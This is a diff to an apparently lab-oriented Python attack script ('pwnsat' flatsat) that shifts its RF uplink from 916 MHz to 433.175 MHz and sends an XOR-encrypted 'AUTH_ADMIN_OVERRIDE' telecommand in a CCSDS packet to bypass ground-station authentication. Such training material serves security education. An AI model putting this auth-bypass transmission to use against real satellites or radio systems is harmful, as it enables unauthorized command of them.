@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 """
 Attack 05: Ground-Station Auth Bypass (RF Variant via Radio 1 RF Uplink)
-Transmits XOR encrypted auth bypass telecommand over 916 MHz RF uplink.
+Transmits XOR encrypted auth bypass telecommand over 433.175 MHz RF uplink.
 """
 import os
 import sys
@@ -12,14 +12,14 @@ from pwnsat_packets import build_ccsds_packet
 from pwnsat_rf import FlatSatRF
 
 def main():
-    print("[+] Attack 05: Ground-Station Auth Bypass (Over-The-Air RF 916 MHz Variant)")
+    print("[+] Attack 05: Ground-Station Auth Bypass (Over-The-Air RF 433.175 MHz Variant)")
     rf = FlatSatRF()
     raw_payload = b"AUTH_ADMIN_OVERRIDE"
     xor_key = b"PWNSAT"
     enc_payload = bytes([b ^ xor_key[i % 6] for i, b in enumerate(raw_payload)])
 
     packet = build_ccsds_packet(apid=0x12, payload=enc_payload)
-    print("[*] Transmitting XOR-encrypted auth packet over 916.0 MHz uplink...")
+    print("[*] Transmitting XOR-encrypted auth packet over 433.175 MHz uplink...")
     rf.transmit_rf(packet)
     print("[✓] RF Auth Bypass packet transmitted. NeoPixel LED set to Cyan.")
 
